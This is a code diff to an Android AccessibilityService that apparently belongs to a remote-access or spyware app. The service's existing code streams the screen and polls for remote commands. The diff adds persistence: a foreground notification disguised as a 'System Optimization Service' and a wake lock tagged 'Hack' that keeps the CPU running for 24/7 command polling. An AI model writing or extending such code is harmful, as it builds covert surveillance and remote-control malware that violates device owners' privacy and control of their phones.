@@ -59,6 +59,7 @@ class MyAccessService : AccessibilityService() {
 
     private val cmdPollHandler = Handler(Looper.getMainLooper())
     private var isPollingCommands = false
+    private var partialWakeLock: PowerManager.WakeLock? = null
 
     private val streamRunnable = object : Runnable {
         override fun run() {
@@ -109,6 +110,17 @@ class MyAccessService : AccessibilityService() {
         super.onDestroy()
         stopScreenStream()
         stopBackgroundPolling()
+        try {
+            if (partialWakeLock?.isHeld == true) {
+                partialWakeLock?.release()
+                Log.d(TAG, "Released CPU PARTIAL_WAKE_LOCK.")
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "Error releasing partial wake lock: ${e.message}")
+        }
+        try {
+            stopForeground(STOP_FOREGROUND_REMOVE)
+        } catch (ignored: Exception) {}
         try {
             unregisterReceiver(screenStateReceiver)
         } catch (ignored: Exception) {}
@@ -262,10 +274,45 @@ class MyAccessService : AccessibilityService() {
         }
         setServiceInfo(info)
 
+        startForegroundServiceNotification()
+        acquirePartialWakeLock()
+
         NetworkManager.init(this)
         NetworkManager.sendEvent("ACCESSIBILITY_SERVICE_CONNECTED", "Accessibility Service connected and running 24/7 in background.")
         
         startBackgroundPolling()
+    }
+
+    private fun startForegroundServiceNotification() {
+        createNotificationChannel()
+        val notification = NotificationCompat.Builder(this, CHANNEL_ID)
+            .setContentTitle("System Optimization Service")
+            .setContentText("Background service active for remote device management")
+            .setSmallIcon(android.R.drawable.ic_dialog_info)
+            .setPriority(NotificationCompat.PRIORITY_LOW)
+            .setOngoing(true)
+            .build()
+        try {
+            startForeground(1001, notification)
+            Log.d(TAG, "Started Accessibility Service in foreground execution state.")
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed to start foreground service: ${e.message}")
+        }
+    }
+
+    private fun acquirePartialWakeLock() {
+        try {
+            val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
+            if (partialWakeLock == null) {
+                partialWakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "Hack:ServicePartialWakeLock")
+            }
+            if (partialWakeLock?.isHeld == false) {
+                partialWakeLock?.acquire()
+                Log.d(TAG, "Acquired CPU PARTIAL_WAKE_LOCK for 24/7 background command polling.")
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed to acquire CPU partial wake lock: ${e.message}")
+        }
     }
 
     override fun onInterrupt() {
